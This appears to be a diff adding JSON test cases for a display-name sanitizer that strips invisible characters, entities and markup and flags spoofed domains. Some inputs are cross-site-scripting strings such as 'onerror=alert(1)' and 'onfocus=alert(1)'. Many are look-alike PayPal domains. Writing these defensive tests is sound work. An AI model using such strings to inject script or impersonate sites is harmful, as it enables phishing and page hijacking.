+   "note": "ZWNJ next to punctuation removed"
+  },
+  {
+   "input": "ا‌1",
+   "clean": "ا1",
+   "isPlainName": true,
+   "note": "ZWNJ next to a digit removed"
+  },
+  {
+   "input": "👍🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻🏻",
+   "clean": "",
+   "isPlainName": false,
+   "note": "one character over 200 scalars is dropped whole"
+  },
+  {
+   "input": "Aःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःःः",
+   "clean": "",
+   "isPlainName": false,
+   "note": "spacing marks: one character over 200 scalars dropped"
+  },
+  {
+   "input": "ok👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨‍👨",
+   "clean": "ok",
+   "isPlainName": true,
+   "note": "ZWJ chain over 200 scalars dropped, rest kept"
+  },
+  {
+   "input": "≮img src=x onerror=alert(1)≯",
+   "clean": "≮img src=x onerror=alert(1)≯",
+   "isPlainName": false,
+   "note": "not-less-than is not markup when cleaned; the decomposed check copy sees \"<\""
+  },
+  {
+   "input": "wlḿ-1-x",
+   "clean": "wlḿ-1-x",
+   "isPlainName": false,
+   "note": "m with acute: the decomposed check copy finds wlm-1"
+  },
+  {
+   "input": "pay‍pal",
+   "clean": "pay‍pal",
+   "isPlainName": true,
+   "note": "ZWJ between Latin letters kept"
+  },
+  {
+   "input": "А‌Б",
+   "clean": "А‌Б",
+   "isPlainName": true,
+   "note": "ZWNJ between Cyrillic letters kept"
+  },
+  {
+   "input": "a‍б",
+   "clean": "aб",
+   "isPlainName": false,
+   "note": "ZWJ between Latin and Cyrillic removed"
+  },
+  {
+   "input": "paypal.c᠋om",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "Mongolian free variation selector in a domain"
+  },
+  {
+   "input": "paypal.c᠏om",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "Mongolian FVS4 in a domain"
+  },
+  {
+   "input": "Call 512‑555‑0100",
+   "clean": "Call 512‐555‐0100",
+   "isPlainName": false,
+   "note": "non-breaking hyphens in a phone number"
+  },
+  {
+   "input": "5󠄀1󠄀2󠄀5󠄀5󠄀5󠄀0󠄀1󠄀0󠄀0󠄀",
+   "clean": "5125550100",
+   "isPlainName": false,
+   "note": "VS17 between phone digits removed"
+  },
+  {
+   "input": "5️⃣1️⃣2️⃣5️⃣5️⃣5️⃣0️⃣",
+   "clean": "5️⃣1️⃣2️⃣5️⃣5️⃣5️⃣0️⃣",
+   "isPlainName": false,
+   "note": "seven keycap digits"
+  },
+  {
+   "input": "x󠄀y",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "variation selector supplement removed"
+  },
+  {
+   "input": "￰x",
+   "clean": "x",
+   "isPlainName": true,
+   "note": "unassigned code point removed"
+  },
+  {
+   "input": "Tom &#38; Jerry",
+   "clean": "Tom #38; Jerry",
+   "isPlainName": false,
+   "note": "numeric character reference"
+  },
+  {
+   "input": "&&#60;",
+   "clean": "#60;",
+   "isPlainName": false,
+   "note": "ampersands removed until none starts a reference"
+  },
+  {
+   "input": "R&amp;D",
+   "clean": "Ramp;D",
+   "isPlainName": false,
+   "note": "named reference inside a word"
+  },
+  {
+   "input": "Rooms 1 2 3 4 5 6 7",
+   "clean": "Rooms 1 2 3 4 5 6 7",
+   "isPlainName": false,
+   "note": "any non-letter separates phone digits"
+  },
+  {
+   "input": "Kitchen 12, Bath 3456",
+   "clean": "Kitchen 12, Bath 3456",
+   "isPlainName": true,
+   "note": "letters break the digit run"
+  },
+  {
+   "input": "۱۲۳۴۵۶۷",
+   "clean": "۱۲۳۴۵۶۷",
+   "isPlainName": false,
+   "note": "Persian digits count"
+  },
+  {
+   "input": "➊➋➌➍➎➏➐",
+   "clean": "➊➋➌➍➎➏➐",
+   "isPlainName": false,
+   "note": "dingbat digits count as numerics"
+  },
+  {
+   "input": "1‍2",
+   "clean": "12",
+   "isPlainName": true,
+   "note": "ZWJ between digits removed"
+  },
+  {
+   "input": "Mix wlm-+3 x",
+   "clean": "Mix wlm-+3 x",
+   "isPlainName": false,
+   "note": "frame prefix with a sign anywhere"
+  },
+  {
+   "input": "Lamp ∕ Desk",
+   "clean": "Lamp ∕ Desk",
+   "isPlainName": false,
+   "note": "division slash folds to a slash in the check"
+  },
+  {
+   "input": "Café क्‍ष",
+   "clean": "Café क्‍ष",
+   "isPlainName": false,
+   "note": "mixed scripts, Devanagari joiner kept"
+  },
+  {
+   "input": "&&&#x3c;",
+   "clean": "#x3c;",
+   "isPlainName": false,
+   "note": "ampersands removed until none starts a reference, hex form"
+  },
+  {
+   "input": "&<amp;",
+   "clean": "amp;",
+   "isPlainName": false,
+   "note": "removing \"<\" leaves a reference behind, removed too"
+  },
+  {
+   "input": "&⁠#60;",
+   "clean": "#60;",
+   "isPlainName": false,
+   "note": "word joiner removed first, then the reference"
+  },
+  {
+   "input": "a ≯ b",
+   "clean": "a ≯ b",
+   "isPlainName": false,
+   "note": "not-greater-than decomposes to \">\" in the check copy"
+  },
+  {
+   "input": "&quot onfocus=alert(1) x",
+   "clean": "quot onfocus=alert(1) x",
+   "isPlainName": false,
+   "note": "legacy reference without \";\" loses its \"&\"; a punctuation mark between letters is not plain"
+  },
+  {
+   "input": "&lt b",
+   "clean": "lt b",
+   "isPlainName": true,
+   "note": "legacy &lt without \";\""
+  },
+  {
+   "input": "&amp x",
+   "clean": "amp x",
+   "isPlainName": true,
+   "note": "legacy &amp without \";\""
+  },
+  {
+   "input": "R&B",
+   "clean": "RB",
+   "isPlainName": true,
+   "note": "\"&\" before a letter goes"
+  },
+  {
+   "input": "A&1",
+   "clean": "A1",
+   "isPlainName": true,
+   "note": "\"&\" before a digit goes"
+  },
+  {
+   "input": "a&",
+   "clean": "a&",
+   "isPlainName": true,
+   "note": "\"&\" at the end stays"
+  },
+  {
+   "input": "&&&&&&&&&&#",
+   "clean": "#",
+   "isPlainName": true,
+   "note": "a run of \"&\" before \"#\" goes in one pass"
+  },
+  {
+   "input": "&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&#",
+   "clean": "&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&&",
+   "isPlainName": true,
+   "note": "cut to 1024 code points first, so the \"#\" is gone and the \"&\" stay"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxscam.com",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "isPlainName": true,
+   "note": "the 1024 cut comes before the 40 cut"
+  },
+  {
+   "input": "shop・com",
+   "clean": "shop・com",
+   "isPlainName": false,
+   "note": "katakana middle dot folds to \".\""
+  },
+  {
+   "input": "shop∙com",
+   "clean": "shop∙com",
+   "isPlainName": false,
+   "note": "bullet operator folds to \".\""
+  },
+  {
+   "input": "shop⋅com",
+   "clean": "shop⋅com",
+   "isPlainName": false,
+   "note": "dot operator folds to \".\""
+  },
+  {
+   "input": "shop‧com",
+   "clean": "shop‧com",
+   "isPlainName": false,
+   "note": "hyphenation point folds to \".\""
+  },
+  {
+   "input": "shop⸱com",
+   "clean": "shop⸱com",
+   "isPlainName": false,
+   "note": "word separator middle dot folds to \".\""
+  },
+  {
+   "input": "shop։com",
+   "clean": "shop։com",
+   "isPlainName": false,
+   "note": "Armenian full stop folds to \".\""
+  },
+  {
+   "input": "shop܁com",
+   "clean": "shop܁com",
+   "isPlainName": false,
+   "note": "Syriac supralinear full stop folds to \".\""
+  },
+  {
+   "input": "shopᐧcom",
+   "clean": "shopᐧcom",
+   "isPlainName": false,
+   "note": "Canadian syllabics final middle dot folds to \".\""
+  },
+  {
+   "input": "shop჻com",
+   "clean": "shop჻com",
+   "isPlainName": false,
+   "note": "Georgian paragraph separator folds to \".\""
+  },
+  {
+   "input": "bit╱ly",
+   "clean": "bit╱ly",
+   "isPlainName": false,
+   "note": "box drawings diagonal folds to \"/\""
+  },
+  {
+   "input": "Call 5🏻1🏻2🏻5🏻5🏻5🏻0",
+   "clean": "Call 5🏻1🏻2🏻5🏻5🏻5🏻0",
+   "isPlainName": false,
+   "note": "skin tones dropped in the check copy, digits join"
+  },
+  {
+   "input": "👋🏽 Hi",
+   "clean": "👋🏽 Hi",
+   "isPlainName": true,
+   "note": "emoji with skin tone stays in the name"
+  },
+  {
+   "input": "wlm-④",
+   "clean": "wlm-4",
+   "isPlainName": false,
+   "note": "frame prefix with a circled digit"
+  },
+  {
+   "input": "WLM-+٣",
+   "clean": "WLM-+٣",
+   "isPlainName": false,
+   "note": "frame prefix, sign and Arabic-Indic digit"
+  },
+  {
+   "input": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA B",
+   "clean": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+   "isPlainName": true,
+   "note": "the cut at 40 leaves a trailing space, trimmed"
+  },
+  {
+   "input": "́́",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only marks is no name"
+  },
+  {
+   "input": " ́ ̂ ",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only marks and spaces is no name"
+  },
+  {
+   "input": "ⴰ‍ⴱ",
+   "clean": "ⴰ‍ⴱ",
+   "isPlainName": true,
+   "note": "Tifinagh letters keep their ZWJ (any script)"
+  },
+  {
+   "input": "Ꭰ‌Ꭱ",
+   "clean": "Ꭰ‌Ꭱ",
+   "isPlainName": true,
+   "note": "Cherokee letters keep their ZWNJ"
+  },
+  {
+   "input": "a‍1",
+   "clean": "a1",
+   "isPlainName": true,
+   "note": "letter and digit: Common never counts, ZWJ goes"
+  },
+  {
+   "input": "́‍́",
+   "clean": "",
+   "isPlainName": false,
+   "note": "Inherited marks never count, ZWJ goes; marks only is no name"
+  },
+  {
+   "input": "❤️️️ x",
+   "clean": "❤️ x",
+   "isPlainName": true,
+   "note": "at most one FE0F after an emoji"
+  },
+  {
+   "input": "a️",
+   "clean": "a",
+   "isPlainName": true,
+   "note": "FE0F after a letter goes"
+  },
+  {
+   "input": "😀​️",
+   "clean": "😀️",
+   "isPlainName": true,
+   "note": "FE0F stays after an emoji once the removed character between them is gone"
+  },
+  {
+   "input": "a​́",
+   "clean": "á",
+   "isPlainName": true,
+   "note": "zero width space removed before normalizing, so the accent joins the letter"
+  },
+  {
+   "input": "⁠́x",
+   "clean": "́x",
+   "isPlainName": true,
+   "note": "word joiner removed before normalizing"
+  },
+  {
+   "input": "🏴󠁧󠁢󠁥󠁮󠁧󠁿‍❤️",
+   "clean": "🏴󠁧󠁢󠁥󠁮󠁧󠁿‍❤️",
+   "isPlainName": true,
+   "note": "a whole flag tag sequence is the emoji neighbour of a ZWJ"
+  },
+  {
+   "input": "😀<‍😀",
+   "clean": "😀😀",
+   "isPlainName": true,
+   "note": "joiner neighbours are judged before markup removal"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxx ́́",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxx ́́",
+   "isPlainName": true,
+   "note": "marks after a space stay with it"
+  },
+  {
+   "input": "&quot onmouseover=x",
+   "clean": "quot onmouseover=x",
+   "isPlainName": false,
+   "note": "&quot without ; is a reference in browsers"
+  },
+  {
+   "input": "a&lt b",
+   "clean": "alt b",
+   "isPlainName": true,
+   "note": "&lt without ;"
+  },
+  {
+   "input": "&&&#",
+   "clean": "#",
+   "isPlainName": true,
+   "note": "a run of & before # goes"
+  },
+  {
+   "input": "Caf&é",
+   "clean": "Caf&é",
+   "isPlainName": false,
+   "note": "& before a non-ASCII letter stays in the name; the decomposed check copy sees &e, so not plain"
+  },
+  {
+   "input": "x & 1",
+   "clean": "x & 1",
+   "isPlainName": true,
+   "note": "& before a space stays"
+  },
+  {
+   "input": "&á́b;",
+   "clean": "&á́b;",
+   "isPlainName": false,
+   "note": "NFKC makes a+acute one letter, so & is before a non-ASCII letter and stays; the check copy sees &a"
+  },
+  {
+   "input": "&का;",
+   "clean": "&का;",
+   "isPlainName": false,
+   "note": "& before a Devanagari letter stays"
+  },
+  {
+   "input": "paypal・com",
+   "clean": "paypal・com",
+   "isPlainName": false,
+   "note": "katakana middle dot folds to a dot"
+  },
+  {
+   "input": "paypal∙com",
+   "clean": "paypal∙com",
+   "isPlainName": false,
+   "note": "bullet operator folds to a dot"
+  },
+  {
+   "input": "paypal⋅com",
+   "clean": "paypal⋅com",
+   "isPlainName": false,
+   "note": "dot operator folds to a dot"
+  },
+  {
+   "input": "paypal‧com",
+   "clean": "paypal‧com",
+   "isPlainName": false,
+   "note": "hyphenation point folds to a dot"
+  },
+  {
+   "input": "paypal։com",
+   "clean": "paypal։com",
+   "isPlainName": false,
+   "note": "Armenian full stop folds to a dot"
+  },
+  {
+   "input": "a╱b",
+   "clean": "a╱b",
+   "isPlainName": false,
+   "note": "box drawing diagonal folds to a slash"
+  },
+  {
+   "input": "paypal.🏻com",
+   "clean": "paypal.🏻com",
+   "isPlainName": false,
+   "note": "skin tone between dot and TLD"
+  },
+  {
+   "input": "paypal🏻.com",
+   "clean": "paypal🏻.com",
+   "isPlainName": false,
+   "note": "skin tone before the dot"
+  },
+  {
+   "input": "ൎ@scammer",
+   "clean": "ൎ@scammer",
+   "isPlainName": false,
+   "note": "@ glued to a prepended letter"
+  },
+  {
+   "input": "free/🏻promo",
+   "clean": "free/🏻promo",
+   "isPlainName": false,
+   "note": "/ glued to a skin tone"
+  },
+  {
+   "input": "www.🏻free",
+   "clean": "www.🏻free",
+   "isPlainName": false,
+   "note": "www. glued to a skin tone"
+  },
+  {
+   "input": "httpsൎ:ൎ/ൎ/x",
+   "clean": "httpsൎ:ൎ/ൎ/x",
+   "isPlainName": false,
+   "note": "slashes glued to prepended letters"
+  },
+  {
+   "input": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa b",
+   "clean": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+   "isPlainName": true,
+   "note": "no trailing space after the 40 cut"
+  },
+  {
+   "input": " ः ",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only a spacing mark and spaces is no name"
+  },
+  {
+   "input": "wlm-〇",
+   "clean": "wlm-〇",
+   "isPlainName": false,
+   "note": "wlm- and any numeric"
+  },
+  {
+   "input": "wlm-+٣-x",
+   "clean": "wlm-+٣-x",
+   "isPlainName": false,
+   "note": "wlm- sign and Arabic-Indic digit"
+  },
+  {
+   "input": "y‍̈",
+   "clean": "ÿ",
+   "isPlainName": true,
+   "note": "ZWJ next to an Inherited mark goes before NFKC, so y and the mark compose"
+  },
+  {
+   "input": "👩󠄀️️",
+   "clean": "👩️",
+   "isPlainName": true,
+   "note": "one FE0F after an emoji, the rest go"
+  },
+  {
+   "input": "scam󠁥́",
+   "clean": "scaḿ",
+   "isPlainName": true,
+   "note": "the tag goes before NFKC, so the mark composes with the real letter before it"
+  },
+  {
+   "input": "A󠁁̊",
+   "clean": "Å",
+   "isPlainName": true,
+   "note": "the tag goes before NFKC; A and the ring compose"
+  },
+  {
+   "input": "<‍😀",
+   "clean": "😀",
+   "isPlainName": true,
+   "note": "a removed < still counts as the joiner's neighbour"
+  },
+  {
+   "input": "🏴󠁧󠁢󠁳󠁣󠁴󠁿‍🔥",
+   "clean": "🏴󠁧󠁢󠁳󠁣󠁴󠁿‍🔥",
+   "isPlainName": true,
+   "note": "a flag tag sequence counts as one emoji next to a ZWJ"
+  },
+  {
+   "input": "Tom &quot Jerry",
+   "clean": "Tom quot Jerry",
+   "isPlainName": true,
+   "note": "ampersand before a letter without ';' (browsers decode &quot) goes"
+  },
+  {
+   "input": "&lt;b&gt;",
+   "clean": "lt;bgt;",
+   "isPlainName": false,
+   "note": "named references without the ampersand are plain text; a punctuation mark between letters is not plain"
+  },
+  {
+   "input": "Rock&Roll",
+   "clean": "RockRoll",
+   "isPlainName": true,
+   "note": "ampersand before a letter goes even inside a word"
+  },
+  {
+   "input": "a&<b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "markup removed first, then the ampersand that now meets a letter"
+  },
+  {
+   "input": "&&&&&#1",
+   "clean": "#1",
+   "isPlainName": true,
+   "note": "a run of ampersands before # goes in one pass"
+  },
+  {
+   "input": "a<‍b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "a removed < still counts as the joiner's neighbour"
+  },
+  {
+   "input": "q́‌b",
+   "clean": "q́b",
+   "isPlainName": true,
+   "note": "an Inherited mark never counts as the joiner's script"
+  },
+  {
+   "input": "α‍β",
+   "clean": "α‍β",
+   "isPlainName": true,
+   "note": "Greek ZWJ Greek kept, any script"
+  },
+  {
+   "input": "あ‍ア",
+   "clean": "あア",
+   "isPlainName": true,
+   "note": "Hiragana and Katakana are different scripts"
+  },
+  {
+   "input": "1‌2",
+   "clean": "12",
+   "isPlainName": true,
+   "note": "digits are Common, the joiner goes"
+  },
+  {
+   "input": "❤️️ x",
+   "clean": "❤️ x",
+   "isPlainName": true,
+   "note": "at most one U+FE0F after an emoji"
+  },
+  {
+   "input": "🏴󠁧󠁢󠁥󠁮󠁧󠁿‍🔥 hot",
+   "clean": "🏴󠁧󠁢󠁥󠁮󠁧󠁿‍🔥 hot",
+   "isPlainName": true,
+   "note": "a flag tag sequence counts as the emoji before a ZWJ"
+  },
+  {
+   "input": "wlm-ↁ",
+   "clean": "wlm-ↁ",
+   "isPlainName": false,
+   "note": "wlm- before any numeric (Nl) is a frame name"
+  },
+  {
+   "input": "a∙bc",
+   "clean": "a∙bc",
+   "isPlainName": false,
+   "note": "bullet operator folds to a dot in the check"
+  },
+  {
+   "input": "paypal🏽.com",
+   "clean": "paypal🏽.com",
+   "isPlainName": false,
+   "note": "skin tone left out of the check copy"
+  },
+  {
+   "input": " ⃝ ",
+   "clean": "",
+   "isPlainName": false,
+   "note": "an enclosing mark and spaces only is no name"
+  },
+  {
+   "input": "paypal⸳com",
+   "clean": "paypal⸳com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2E33 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal𐄁com",
+   "clean": "paypal𐄁com",
+   "isPlainName": false,
+   "note": "look-alike dot U+10101 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal༌com",
+   "clean": "paypal་com",
+   "isPlainName": false,
+   "note": "look-alike dot U+0F0C between a word and 2+ letters"
+  },
+  {
+   "input": "paypal᛫com",
+   "clean": "paypal᛫com",
+   "isPlainName": false,
+   "note": "look-alike dot U+16EB between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⦁com",
+   "clean": "paypal⦁com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2981 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal•com",
+   "clean": "paypal•com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2022 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal◦com",
+   "clean": "paypal◦com",
+   "isPlainName": false,
+   "note": "look-alike dot U+25E6 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal܂com",
+   "clean": "paypal܂com",
+   "isPlainName": false,
+   "note": "look-alike dot U+0702 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal꓿com",
+   "clean": "paypal꓿com",
+   "isPlainName": false,
+   "note": "look-alike dot U+A4FF between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⸰com",
+   "clean": "paypal⸰com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2E30 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⸼com",
+   "clean": "paypal⸼com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2E3C between a word and 2+ letters"
+  },
+  {
+   "input": "paypal።com",
+   "clean": "paypal።com",
+   "isPlainName": false,
+   "note": "look-alike dot U+1362 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal꘎com",
+   "clean": "paypal꘎com",
+   "isPlainName": false,
+   "note": "look-alike dot U+A60E between a word and 2+ letters"
+  },
+  {
+   "input": "paypal¸com",
+   "clean": "paypal ̧com",
+   "isPlainName": false,
+   "note": "look-alike dot U+00B8 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal˙com",
+   "clean": "paypal ̇com",
+   "isPlainName": false,
+   "note": "look-alike dot U+02D9 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal﹒com",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "look-alike dot U+FE52 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⸞com",
+   "clean": "paypal⸞com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2E1E between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⊙com",
+   "clean": "paypal⊙com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2299 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⚬com",
+   "clean": "paypal⚬com",
+   "isPlainName": false,
+   "note": "look-alike dot U+26AC between a word and 2+ letters"
+  },
+  {
+   "input": "paypal⸮com",
+   "clean": "paypal⸮com",
+   "isPlainName": false,
+   "note": "look-alike dot U+2E2E between a word and 2+ letters"
+  },
+  {
+   "input": "paypal་com",
+   "clean": "paypal་com",
+   "isPlainName": false,
+   "note": "look-alike dot U+0F0B between a word and 2+ letters"
+  },
+  {
+   "input": "paypal᠆com",
+   "clean": "paypal᠆com",
+   "isPlainName": false,
+   "note": "look-alike dot U+1806 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal᠃com",
+   "clean": "paypal᠃com",
+   "isPlainName": false,
+   "note": "look-alike dot U+1803 between a word and 2+ letters"
+  },
+  {
+   "input": "paypal𐩐com",
+   "clean": "paypal𐩐com",
+   "isPlainName": false,
+   "note": "look-alike dot U+10A50 between a word and 2+ letters"
+  },
+  {
+   "input": "paypalॴcom",
+   "clean": "paypalॴcom",
+   "isPlainName": false,
+   "note": "look-alike dot U+0974 between a word and 2+ letters"
